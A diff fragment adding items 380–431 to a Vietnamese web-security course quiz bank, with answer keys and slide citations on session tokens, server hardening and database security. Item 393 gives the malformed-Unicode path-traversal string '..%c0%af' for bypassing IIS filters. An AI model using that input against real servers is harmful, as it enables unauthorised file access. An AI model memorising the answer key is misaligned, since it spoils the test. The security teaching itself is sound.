+    "question": "Ví dụ về token phiên được sinh từ bộ tạo số ngẫu nhiên yếu trong bài giảng là lỗi tạo số ngẫu nhiên dễ đoán trong thư viện:",
+    "options": [
+      "java.util.Random",
+      "java.math.BigInteger",
+      "java.util.UUID",
+      "java.security.SecureRandom"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.33 (không có trong GT): \"VD: Lỗi tạo số ngẫu nhiên dễ đoán trong thư viện java.util.Random\""
+  },
+  {
+    "id": 381,
+    "chapter": "Chương 3",
+    "question": "Trong rò rỉ token trong ghi logs, phần logs chứa token thường là:",
+    "options": [
+      "thông tin trình duyệt (User-Agent)",
+      "tên máy chủ (Host)",
+      "link tham chiếu (referer)",
+      "dòng trạng thái của đáp ứng"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.36 (GT tr.78): \"Phần logs chứa token thường là link tham chiếu (referer).\""
+  },
+  {
+    "id": 382,
+    "chapter": "Chương 3",
+    "question": "Máy chủ có thể sử dụng các thuộc tính ... trong lệnh Set-cookie để thay đổi phạm vi áp dụng của cookie.",
+    "options": [
+      "secure và httponly",
+      "name và value",
+      "expires và max-age",
+      "domain và path"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.40 (GT tr.80): \"Máy chủ có thể sử dụng các thuộc tính domain và path trong lệnh Set-cookie để thay đổi phạm vi áp dụng của cookie.\""
+  },
+  {
+    "id": 383,
+    "chapter": "Chương 3",
+    "question": "Để bảo vệ token trong cả vòng đời, thay vì đưa token của phiên vào URL, nên đưa vào ... và sử dụng phương thức ...",
+    "options": [
+      "chuỗi truy vấn / POST",
+      "các trường ẩn / POST",
+      "các trường ẩn / GET",
+      "header Referer / GET"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.44 (GT tr.80): \"Không nên đưa token của phiên vào URL như một tham số do dễ dàng bị lấy/thay đổi. Nên đưa vào các trường ẩn và sử dụng phương thức POST.\""
+  },
+  {
+    "id": 384,
+    "chapter": "Chương 3",
+    "question": "Nhược điểm của việc sử dụng token để xác thực từng trang là:",
+    "options": [
+      "token phải được truyền trên URL nên dễ bị lộ",
+      "bắt buộc người dùng đăng nhập lại ở mỗi trang",
+      "không ngăn chặn được các tấn công vào token và phiên",
+      "làm chậm cả hệ thống và vô hiệu hóa các tính năng Forward và Back của trình duyệt"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.47 (GT tr.81): \"Nhược điểm: làm chậm cả hệ thống và vô hiệu hóa các tính năng Forward và Back của trình duyệt.\""
+  },
+  {
+    "id": 385,
+    "chapter": "Chương 3",
+    "question": "Tạm khóa địa chỉ IP khởi nguồn tấn công phiên kiểu vét cạn có thể cấm cả người dùng bình thường khi:",
+    "options": [
+      "người dùng sử dụng giao thức HTTPS",
+      "người dùng sử dụng nhiều trình duyệt khác nhau",
+      "nhiều user cùng chia sẻ địa chỉ IP kiểu NAT hoặc sau tường lửa",
+      "token phiên được sinh ngẫu nhiên"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.49 (GT tr.82): \"Có thể tạm khóa địa chỉ IP khởi nguồn tấn công; Tuy nhiên, nếu nhiều user cùng chia sẻ địa chỉ IP kiểu NAT hoặc sau tường lửa, khóa IP có thể cấm người dùng bình thường.\""
+  },
+  {
+    "id": 386,
+    "chapter": "Chương 3",
+    "question": "Tính năng cho phép kết thúc ngay phiên làm việc khi nhận được yêu cầu bất thường hoặc có dấu hiệu tấn công chèn mã được gọi là:",
+    "options": [
+      "Kết thúc phiên kiểu phản ứng",
+      "Sử dụng token cho từng trang",
+      "Kết thúc phiên theo thời gian hết hạn",
+      "Kết thúc phiên kiểu chủ động"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.50 (GT tr.82): \"Kết thúc phiên kiểu phản ứng: một số ứng dụng đòi hỏi mức an ninh cao, như các ứng dụng ngân hàng, trong đó đưa thêm tính năng cho phép kết thúc ngay phiên làm việc khi: Nhận được yêu cầu bất thường; Có dấu hiệu tấn công chèn mã\""
+  },
+  {
+    "id": 387,
+    "chapter": "Chương 3",
+    "question": "File phpinfo.php dùng cho quản trị, cho phép đọc thông tin cấu hình, là ví dụ của loại nội dung ngầm định nào?",
+    "options": [
+      "Các tính năng đặc biệt",
+      "Các tính năng mẫu",
+      "Các tính năng gỡ rối và kiểm thử",
+      "Tài liệu hướng dẫn quản trị máy chủ"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.55 (GT tr.66): \"Các nội dung ngầm định: Các tính năng gỡ rối và kiểm thử ▪ VD: phpinfo.php dùng cho quản trị cho phép đọc thông tin cấu hình.\""
+  },
+  {
+    "id": 388,
+    "chapter": "Chương 3",
+    "question": "Lỗi điển hình ở tính năng PL/SQL gateway là ví dụ về các tính năng đặc biệt của máy chủ web nào?",
+    "options": [
+      "iPlanet",
+      "Apache Tomcat",
+      "Microsoft IIS",
+      "Oracle Application Server"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.58 (GT tr.66): \"VD: Một trong các lỗi điển hình xảy ra ở tính năng PL/SQL gateway của máy chủ Oracle Application Server (máy chủ web của Oracle).\""
+  },
+  {
+    "id": 389,
+    "chapter": "Chương 3",
+    "question": "Khi nhận yêu cầu truy nhập 1 thư mục không có trang ngầm định và cấu hình không cho phép liệt kê thư mục, máy chủ web trả về thông báo lỗi mã:",
+    "options": [
+      "401",
+      "402",
+      "403",
+      "404"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.59 (GT tr.67): \"Nếu trong thư mục không tồn tại trang ngầm định, máy chủ web có thể: Trả về thông báo lỗi mã 403 (cấm truy nhập) nếu không cho phép liệt kê thư mục\""
+  },
+  {
+    "id": 390,
+    "chapter": "Chương 3",
+    "question": "Phương thức \"nguy hiểm\" nào của máy chủ web cho phép chuyển vị trí một tài nguyên?",
+    "options": [
+      "PUT",
+      "SEARCH",
+      "COPY",
+      "MOVE"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.61 (GT tr.68): \"MOVE : cho phép chuyển vị trí một tài nguyên\""
+  },
+  {
+    "id": 391,
+    "chapter": "Chương 3",
+    "question": "Theo định hướng cấu hình máy chủ web, với thư mục lưu các file tải lên, chỉ cấp quyền:",
+    "options": [
+      "đọc, ghi (không thực hiện)",
+      "đọc, thực hiện (không ghi)",
+      "ghi, thực hiện (không đọc)",
+      "đọc (không ghi, không thực hiện)"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.64 (GT tr.69): \"Với thư mục lưu các file tải lên, chỉ cấp quyền đọc, ghi (không thực hiện).\""
+  },
+  {
+    "id": 392,
+    "chapter": "Chương 3",
+    "question": "Sâu Nimda và Code Red năm 2001 khai thác lỗi tràn bộ đệm trong:",
+    "options": [
+      "Microsoft IIS ISAPI Extensions",
+      "iPlanet Search",
+      "Apache Chunked Encoding",
+      "Microsoft IIS WebDav"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.67 (GT tr.69): \"Điển hình là sâu Nimda và Code Red khai thác lỗi tràn bộ đệm trong Internet Printing Protocol extension và Index Server extension vào năm 2001.\""
+  },
+  {
+    "id": 393,
+    "chapter": "Chương 3",
+    "question": "Để vượt qua bộ lọc chuỗi duyệt đường dẫn của máy chủ Microsoft IIS, tin tặc có thể dùng chuỗi mã hóa unicode sai nào?",
+    "options": [
+      "..%c0%af",
+      "..%3f",
+      "..%20",
+      "..%2e%2e"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.78 (GT tr.71): \"VD: Tin tặc có thể sử dụng chuỗi mã hóa unicode sai để biểu diễn chuỗi duyệt đường dẫn ..%c0%af. Khi hệ thống giải mã sẽ bỏ qua lỗi mã hóa và chuyển thành ..\\.\""
+  },
+  {
+    "id": 394,
+    "chapter": "Chương 3",
+    "question": "Theo phân loại mã scripts trong bài giảng, đâu là mã biên dịch?",
+    "options": [
+      "Perl",
+      "PHP",
+      "ASP.NET (VB.NET hoặc C#)",
+      "ASP"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.97 (GT tr.84): \"Mã biên dịch: các mã scripts được biên dịch thành mã thực hiện hoặc mã trung gian. C++ (dưới dạng EXE hoặc DLL); JSP/Java; ASP.NET (VB.NET hoặc C#)\""
+  },
+  {
+    "id": 395,
+    "chapter": "Chương 3",
+    "question": "Các file backup (.bak, .backup, .1, .2) còn sót trên máy chủ dịch vụ có thể làm rò rỉ mã scripts vì:",
+    "options": [
+      "chúng luôn được lưu ở dạng rõ trong CSDL",
+      "máy chủ web không coi chúng là file scripts nên trả thẳng mã nguồn cho trình duyệt",
+      "chúng được tự động liệt kê trong trang ngầm định",
+      "máy chủ web thực hiện chúng với quyền quản trị"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.98 (GT tr.84): \"Máy chủ web không coi các file backup là các file scripts nên không thực hiện, mà trả thẳng mã nguồn cho trình duyệt.\""
+  },
+  {
+    "id": 396,
+    "chapter": "Chương 3",
+    "question": "Sử dụng cổng không chuẩn (8000, 8080,...) và URL riêng cho trang nội bộ, trang quản trị là ví dụ của phương pháp:",
+    "options": [
+      "phòng vệ có chiều sâu",
+      "giữ bí mật mã nguồn",
+      "liệt kê và duyệt các thư mục",
+      "ẩn thông tin truy nhập (obscurity)"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.100 (GT tr.84): \"Sử dụng cổng không chuẩn cho trang nội bộ, trang quản trị. VD các cổng 8000, 8080,...\""
+  },
+  {
+    "id": 397,
+    "chapter": "Chương 3",
+    "question": "Thành phần nào trong kiến trúc trình duyệt web là CSDL cục bộ lưu các files cache, Cookies, History,...?",
+    "options": [
+      "Networking",
+      "Rendering Engine",
+      "Data Storage",
+      "UI Backend"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.106 (GT tr.86): \"Data Storage (Kho chứa dữ liệu) ▪ Một CSDL cục bộ trên máy cài trình duyệt có nhiệm vụ lưu các dữ liệu cho trình duyệt hoạt động: Các files cache, Cookies, History,...\""
+  },
+  {
+    "id": 398,
+    "chapter": "Chương 3",
+    "question": "Với plug-in an ninh Web of Trust, biểu tượng mầu vàng cho biết trang web:",
+    "options": [
+      "an toàn",
+      "cần cẩn thận",
+      "không nên mở",
+      "chưa được đánh giá"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.115 (GT tr.88): \"Web of Trust: Công cụ đánh giá độ an toàn của 1 trang web • Biểu tượng mầu xanh: an toàn • Biểu tượng mầu vàng: cần cẩn thận • Biểu tượng mầu đỏ: không nên mở\""
+  },
+  {
+    "id": 399,
+    "chapter": "Chương 4",
+    "question": "Theo định hướng thiết kế ứng dụng web an toàn về vấn đề kiểm tra đầu vào, tối thiểu cần kiểm tra:",
+    "options": [
+      "kiểu, kích thước, định dạng và nguồn gốc",
+      "kiểu, mã hóa, định dạng và phạm vi",
+      "kích thước, định dạng, nội dung và thời gian",
+      "kiểu, kích thước, định dạng và phạm vi"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.13 (GT tr.95): \"Vấn đề kiểm tra đầu vào … Tối thiểu cần kiểm tra kiểu, kích thước, định dạng và phạm vi\""
+  },
+  {
+    "id": 400,
+    "chapter": "Chương 4",
+    "question": "Theo định hướng thiết kế về các dữ liệu nhạy cảm, cần tránh gửi dữ liệu nhạy cảm sử dụng:",
+    "options": [
+      "HTTP-POST",
+      "các trường ẩn của form",
+      "SSL/TLS",
+      "HTTP-GET"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.15 (không có trong GT): \"Không lưu các dữ liệu nhạy cảm trong các cookie cố định ▪ Tránh gửi dữ liệu nhạy cảm sử dụng HTTP-GET\""
+  },
+  {
+    "id": 401,
+    "chapter": "Chương 4",
+    "question": "Theo định hướng thiết kế về Mã hóa, không nên sử dụng các mô đun mã hóa ...",
+    "options": [
+      "đã được test kỹ",
+      "tự phát triển",
+      "có sẵn trên các nền tảng",
+      "đã được chuẩn hóa"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.17 (GT tr.96): \"Không nên sử dụng các mô đun mã hóa tự phát triển. Nên sử dụng các mô đun có sẵn trên các nền tảng đã được test kỹ\""
+  },
+  {
+    "id": 402,
+    "chapter": "Chương 4",
+    "question": "Đâu KHÔNG phải là một định hướng thiết kế về Quản lý các ngoại lệ?",
+    "options": [
+      "Không ghi logs các dữ liệu nhạy cảm như mật khẩu",
+      "Xem xét sử dụng khung quản lý ngoại lệ tập trung",
+      "Nên thay đổi khóa định kỳ",
+      "Sử dụng kỹ thuật xử lý ngoại lệ có cấu trúc"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.17 (GT tr.96): \"Quản lý các ngoại lệ ▪ Sử dụng kỹ thuật xử lý ngoại lệ có cấu trúc ▪ Không tiết lộ các chi tiết nhạy cảm về ứng dụng ▪ Không ghi logs các dữ liệu nhạy cảm như mật khẩu ▪ Xem xét sử dụng khung quản lý ngoại lệ tập trung\""
+  },
+  {
+    "id": 403,
+    "chapter": "Chương 4",
+    "question": "Đâu KHÔNG thuộc nội dung xem xét/đánh giá mã nguồn mà thuộc xem xét/đánh giá việc triển khai?",
+    "options": [
+      "Xem xét mã truy cập dữ liệu",
+      "Xem xét cấu hình máy chủ CSDL",
+      "Tìm kiếm lỗ hổng chèn mã SQL",
+      "Tìm các chuỗi được hard-coded"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.22 (không có trong GT): \"Xem xét/đánh giá việc triển khai ❖ Xem xét cấu hình máy chủ nền ❖ Xem xét cấu hình máy chủ web ❖ Xem xét cấu hình ứng dụng web ❖ Xem xét cấu hình máy chủ CSDL ❖ Xem xét cấu hình mạng.\""
+  },
+  {
+    "id": 404,
+    "chapter": "Chương 4",
+    "question": "Theo lời khuyên \"Các dịch vụ không nên được cấp quyền hệ thống hoặc quản trị\", nên sử dụng ... cho các truy nhập giữa các máy.",
+    "options": [
+      "Domain User Account",
+      "Guest Account",
+      "Domain Admin Account",
+      "Local System Account"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.26 (không có trong GT): \"Sử dụng Domain User Account cho các truy nhập giữa các máy\""
+  },
+  {
+    "id": 405,
+    "chapter": "Chương 4",
+    "question": "Công cụ nào được khuyến nghị sử dụng để kiểm tra kép khi thực hiện các thực tế tốt nhất về máy chủ MS SQL?",
+    "options": [
+      "Microsoft Baseline Security Analyzer",
+      "Microsoft SQL Server Best Practices Analyzer",
+      "SQL Server Profiler",
+      "SQLmap"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.27 (GT tr.100): \"Sử dụng Microsoft SQL Server Best Practices Analyzer để kiểm tra kép.\""
+  },
+  {
+    "id": 406,
+    "chapter": "Chương 4",
+    "question": "Để bảo vệ các khóa mật mã, có thể sử dụng các hệ thống phần cứng như ... hay mô đun phần mềm như ...",
+    "options": [
+      "Trusted Platform Module / Best Practices Analyzer",
+      "Hardware Security Module / Web of Trust",
+      "Data Protection API / Hardware Security Module",
+      "Hardware Security Module / Data Protection API"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.28 (không có trong GT): \"Cần có các biện pháp bảo vệ các khóa mật mã, như sử dụng các hệ thống phần cứng (Hardware Security Module), hay mô đun phần mềm như Data Protection API,…\""
+  },
+  {
+    "id": 407,
+    "chapter": "Chương 4",
+    "question": "Khi triển khai theo nguyên tắc \"Phòng vệ nhiều lớp\", nên sử dụng kiến trúc ... cho các ứng dụng web, ví dụ CSDL không nên được kết nối trực tiếp từ Internet.",
+    "options": [
+      "2 lớp hoặc 3 lớp",
+      "1 lớp hoặc 2 lớp",
+      "1 lớp duy nhất",
+      "3 lớp hoặc 4 lớp"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.31 (không có trong GT): \"Nên sử dụng kiến trúc 2 lớp hoặc 3 lớp cho các ứng dụng web • VD: CSDL không nên được kết nối trực tiếp từ Internet\""
+  },
+  {
+    "id": 408,
+    "chapter": "Chương 4",
+    "question": "Theo lời khuyên \"Tắt các thông báo lỗi chi tiết đến người dùng\", cần thiết lập ứng dụng web chỉ thông báo lỗi chi tiết cho ...",
+    "options": [
+      "tất cả người dùng",
+      "trình duyệt của người quản trị",
+      "hệ thống cục bộ",
+      "người dùng đã đăng nhập"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.32 (GT tr.97): \"Thiết lập ứng dụng web chỉ thông báo lỗi chi tiết cho hệ thống cục bộ\""
+  },
+  {
+    "id": 409,
+    "chapter": "Chương 4",
+    "question": "Theo 10 quy tắc quản trị bảo mật: \"An ninh không phải là ... mà nó là ...\"",
+    "options": [
+      "tránh rủi ro / quản lý rủi ro",
+      "quản lý rủi ro / tránh rủi ro",
+      "tránh rủi ro / chấp nhận rủi ro",
+      "công nghệ / quản lý rủi ro"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.33 (GT tr.97): \"An ninh không phải là tránh rủi ro mà nó là quản lý rủi ro\""
+  },
+  {
+    "id": 410,
+    "chapter": "Chương 4",
+    "question": "\"Hy vọng cho điều tốt nhất, chuẩn bị cho điều xấu nhất\" là lưu ý thuộc lời khuyên nào?",
+    "options": [
+      "Cần có biện pháp bảo vệ các tài nguyên",
+      "Nắm được 10 quy tắc quản trị bảo mật",
+      "Có kế hoạch phản ứng với sự cố mất ATTT",
+      "Phân tích mã nguồn"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C4 tr.34 (không có trong GT): \"Hy vọng cho điều tốt nhất, chuẩn bị cho điều xấu nhất\""
+  },
+  {
+    "id": 411,
+    "chapter": "Chương 5",
+    "question": "Cơ sở dữ liệu (Database) được sử dụng rất phổ biến để: Hỗ trợ các ứng dụng lưu trữ và quản lý thông tin; Lưu trữ an toàn các thông tin nhạy cảm; ...; Quản lý các kho dữ liệu.",
+    "options": [
+      "Xử lý các giao dịch trực tuyến",
+      "Xử lý các giao dịch ngoại tuyến",
+      "Quản lý các giao dịch trực tuyến",
+      "Xử lý các truy vấn trực tuyến"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.4 (GT tr.103): \"Xử lý các giao dịch trực tuyến: Các CSDL hỗ trợ các thao tác xem, cập nhật dữ liệu nhanh chóng, hiệu quả.\""
+  },
+  {
+    "id": 412,
+    "chapter": "Chương 5",
+    "question": "Dữ liệu trong các CSDL quan hệ có quan hệ logic tương đối chặt chẽ (thông qua ...).",
+    "options": [
+      "các trường khóa",
+      "các khung nhìn",
+      "các chỉ mục",
+      "các thủ tục"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.5 (GT tr.103): \"Dữ liệu trong các CSDL quan hệ có quan hệ logic tương đối chặt chẽ (thông qua các trường khóa).\""
+  },
+  {
+    "id": 413,
+    "chapter": "Chương 5",
+    "question": "CSDL của Facebook.com lưu trữ hồ sơ của hơn ... người dùng thường xuyên trong tháng (tính đến tháng 8.2020).",
+    "options": [
+      "2,7 tỷ",
+      "1,7 tỷ",
+      "1,79 tỷ",
+      "3,7 tỷ"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.6 (GT tr.104 – GT ghi số liệu khác: 2,9 tỷ, quý 2/2021): \"CSDL của Facebook.com lưu trữ hồ sơ của hơn 2,7 tỷ người dùng thường xuyên trong tháng (tính đến tháng 8.2020). Trong đó có 1,79 tỷ người dùng hàng ngày.\""
+  },
+  {
+    "id": 414,
+    "chapter": "Chương 5",
+    "question": "Hệ quản trị CSDL (Database Management System - DBMS) là một tập các chương trình cho phép người dùng ... các CSDL.",
+    "options": [
+      "sao lưu và khôi phục",
+      "truy vấn và cập nhật",
+      "thiết kế và kiểm thử",
+      "tạo lập và duy trì"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.7 (GT tr.103): \"Hệ quản trị CSDL (Database Management System - DBMS) là một tập các chương trình cho phép người dùng tạo lập và duy trì các CSDL\""
+  },
+  {
+    "id": 415,
+    "chapter": "Chương 5",
+    "question": "Các thao tác CSDL mà hệ quản trị CSDL (DBMS) cho phép thực hiện gồm:",
+    "options": [
+      "Định nghĩa, Xây dựng, Xử lý, Bảo mật",
+      "Định nghĩa, Xây dựng, Xử lý, Chia sẻ",
+      "Định nghĩa, Thiết kế, Xử lý, Chia sẻ",
+      "Khai báo, Xây dựng, Truy vấn, Chia sẻ"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.7 (GT tr.103-104): \"Cho phép thực hiện các thao tác CSDL: Định nghĩa; Xây dựng; Xử lý; Chia sẻ.\""
+  },
+  {
+    "id": 416,
+    "chapter": "Chương 5",
+    "question": "Đâu KHÔNG phải là một hệ quản trị CSDL quan hệ phổ biến được liệt kê trong bài giảng?",
+    "options": [
+      "Oracle ASO",
+      "SAP Sybase",
+      "MariaDB",
+      "Informix"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.8 (GT tr.104): \"Các hệ quản trị CSDL quan hệ phổ biến: Oracle RDBMS, IBM DB2, Microsoft SQL Server, MySQL, SAP Sybase, Informix, PostgreSQL, SQLLite, MariaDB, Microsoft Access,…\""
+  },
+  {
+    "id": 417,
+    "chapter": "Chương 5",
+    "question": "Hệ thống CSDL (Database System) bao gồm:",
+    "options": [
+      "Các CSDL và các ứng dụng truy vấn",
+      "Các CSDL và người dùng CSDL",
+      "Các CSDL và Hệ quản trị CSDL",
+      "Hệ quản trị CSDL và hệ điều hành"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.9 (GT tr.104): \"Hệ thống CSDL (Database System) bao gồm: Các CSDL và Hệ quản trị CSDL.\""
+  },
+  {
+    "id": 418,
+    "chapter": "Chương 5",
+    "question": "Có bao nhiêu mô hình truy nhập CSDL được nêu trong bài giảng?",
+    "options": [
+      "2",
+      "3",
+      "4",
+      "5"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.10 (GT tr.104): \"Các mô hình truy nhập CSDL: Người dùng/máy khách truy nhập trực tiếp CSDL; Người dùng/máy khách truy nhập gián tiếp CSDL; Người dùng/máy khách truy nhập gián tiếp CSDL (có tường lửa riêng).\""
+  },
+  {
+    "id": 419,
+    "chapter": "Chương 5",
+    "question": "Người dùng/máy khách truy nhập gián tiếp CSDL (có ... ).",
+    "options": [
+      "máy chủ web riêng cho CSDL",
+      "VPN riêng cho CSDL",
+      "tường lửa riêng cho CSDL",
+      "proxy riêng cho ứng dụng web"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.13 (GT tr.104-105): \"Người dùng/máy khách truy nhập gián tiếp CSDL (có tường lửa riêng cho CSDL)\""
+  },
+  {
+    "id": 420,
+    "chapter": "Chương 5",
+    "question": "Các đối tượng (objects) chính trong CSDL gồm:",
+    "options": [
+      "Role, Table, View, Stored Procedure, Function",
+      "User, Table, View, Stored Procedure, Function",
+      "User, Table, Index, Stored Procedure, Function",
+      "User, Table, View, Trigger, Function"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.14 (GT tr.106): \"Các đối tượng (objects) chính trong CSDL: User (Người dùng); Table (Bảng); View (Khung nhìn); Stored Procedure (Thủ tục); Function (Hàm)\""
+  },
+  {
+    "id": 421,
+    "chapter": "Chương 5",
+    "question": "User (Người dùng): Là người dùng CSDL, được phép truy nhập và thực hiện các thao tác dữ liệu theo ... được gán sẵn.",
+    "options": [
+      "nhóm (group)",
+      "quyền (privilege)",
+      "chính sách (policy)",
+      "vai trò (role)"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.15 (GT tr.106): \"User (Người dùng): Là người dùng CSDL, được phép truy nhập và thực hiện các thao tác dữ liệu theo vai trò (role) được gán sẵn.\""
+  },
+  {
+    "id": 422,
+    "chapter": "Chương 5",
+    "question": "Table (Bảng): Gồm ... để quản lý và lưu trữ dữ liệu.",
+    "options": [
+      "các cột (bản ghi) và các dòng (thuộc tính, trường)",
+      "các cột (thuộc tính, trường) và các dòng (bản ghi)",
+      "các cột (thuộc tính, trường) và các dòng (khung nhìn)",
+      "các cột (khóa, chỉ mục) và các dòng (bản ghi)"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.16 (GT tr.107): \"Table (Bảng): Gồm các cột (thuộc tính, trường) và các dòng (bản ghi) để quản lý và lưu trữ dữ liệu.\""
+  },
+  {
+    "id": 423,
+    "chapter": "Chương 5",
+    "question": "View (Khung nhìn): Là các bảng ... được tạo bởi các câu lệnh truy vấn dữ liệu.",
+    "options": [
+      "tạm thời",
+      "hệ thống",
+      "vật lý",
+      "logic"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.17 (GT tr.107): \"View (Khung nhìn): Là các bảng logic được tạo bởi các câu lệnh truy vấn dữ liệu.\""
+  },
+  {
+    "id": 424,
+    "chapter": "Chương 5",
+    "question": "Stored Procedure (Thủ tục) được lưu trong CSDL và đã được dịch nên ... các câu truy vấn trực tiếp/truy vấn động.",
+    "options": [
+      "an toàn hơn",
+      "linh hoạt hơn",
+      "chậm hơn",
+      "nhanh hơn"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.18 (GT tr.108): \"Thủ thục được lưu trong CSDL và đã được dịch nên nhanh hơn các câu truy vấn trực tiếp/truy vấn động.\""
+  },
+  {
+    "id": 425,
+    "chapter": "Chương 5",
+    "question": "Function (Hàm) nhận giá trị trả về (có thể là ...).",
+    "options": [
+      "giá trị đơn hoặc một khung nhìn",
+      "giá trị đơn hoặc một bảng",
+      "một bảng hoặc một thủ tục",
+      "giá trị logic hoặc một bảng"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.20 (GT tr.108): \"Function (Hàm): Gồm một tập các câu lệnh xử lý dữ liệu; Hàm chấp nhận các tham số đầu vào; Hàm nhận giá trị trả về (có thể là giá trị đơn hoặc một bảng).\""
+  },
+  {
+    "id": 426,
+    "chapter": "Chương 5",
+    "question": "Bảo mật cơ sở dữ liệu được sử dụng để bảo vệ dữ liệu tránh bị: (Chọn nhiều đáp án đúng)",
+    "options": [
+      "Trộm cắp",
+      "Nghe lén",
+      "Đột nhập",
+      "Sao chép",
+      "Lạm dụng"
+    ],
+    "answer": [
+      0,
+      2,
+      4
+    ],
+    "type": "MSQ",
+    "explanation": "SL C5 tr.21 (GT tr.108): \"Bảo mật cơ sở dữ liệu ... được sử dụng để bảo vệ dữ liệu tránh bị: Trộm cắp, Lạm dụng, Các hành động không mong muốn, Đột nhập, Tấn công.\""
+  },
+  {
+    "id": 427,
+    "chapter": "Chương 5",
+    "question": "Đâu KHÔNG phải là một trong 3 thuộc tính cơ bản của an toàn cơ sở dữ liệu mà bảo mật CSDL cần đảm bảo?",
+    "options": [
+      "Bí mật (Confidentiality)",
+      "Xác thực (Authentication)",
+      "Sẵn dùng (Availability)",
+      "Toàn vẹn (Integrity)"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.22 (GT tr.108): \"Mục đích của bảo mật cơ sở dữ liệu là đảm bảo 3 thuộc tính cơ bản của an toàn cơ sở dữ liệu: Bí mật (Confidentiality), Toàn vẹn (Integrity), Sẵn dùng (Availability)\""
+  },
+  {
+    "id": 428,
+    "chapter": "Chương 5",
+    "question": "Tính bí mật có thể được đảm bảo thông qua kiểm soát truy nhập (ở mức hệ quản trị CSDL), gồm:",
+    "options": [
+      "Xác thực và Mã hóa",
+      "Xác thực và Trao quyền",
+      "Nhận dạng và Kiểm toán",
+      "Trao quyền và Ghi log"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.23 (GT tr.108): \"Tính bí mật có thể được đảm bảo thông qua kiểm soát truy nhập (ở mức hệ quản trị CSDL); Xác thực (Authetication) và; Trao quyền (Authorisation).\""
+  },
+  {
+    "id": 429,
+    "chapter": "Chương 5",
+    "question": "Đâu KHÔNG phải là biện pháp bảo mật bổ sung để đảm bảo tính bí mật của CSDL được nêu trong bài giảng?",
+    "options": [
+      "Bảo vệ vật lý",
+      "Tường lửa",
+      "Các ràng buộc dữ liệu (Constraints)",
+      "Mã hóa"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.23 (GT tr.109): \"Ngoài ra, tính bí mật có thể được đảm bảo bởi nhiều biện pháp bảo mật bổ sung: Bảo vệ vật lý, Tường lửa, Mã hóa,...\""
+  },
+  {
+    "id": 430,
+    "chapter": "Chương 5",
+    "question": "Toàn vẹn (Integrity): dữ liệu chỉ có thể được ... bởi những người dùng có thẩm quyền.",
+    "options": [
+      "sửa đổi",
+      "truy nhập",
+      "sao chép",
+      "xem"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.25 (GT tr.109): \"Toàn vẹn (Integrity): dữ liệu chỉ có thể được sửa đổi bởi những người dùng có thẩm quyền.\""
+  },
+  {
+    "id": 431,
+    "chapter": "Chương 5",
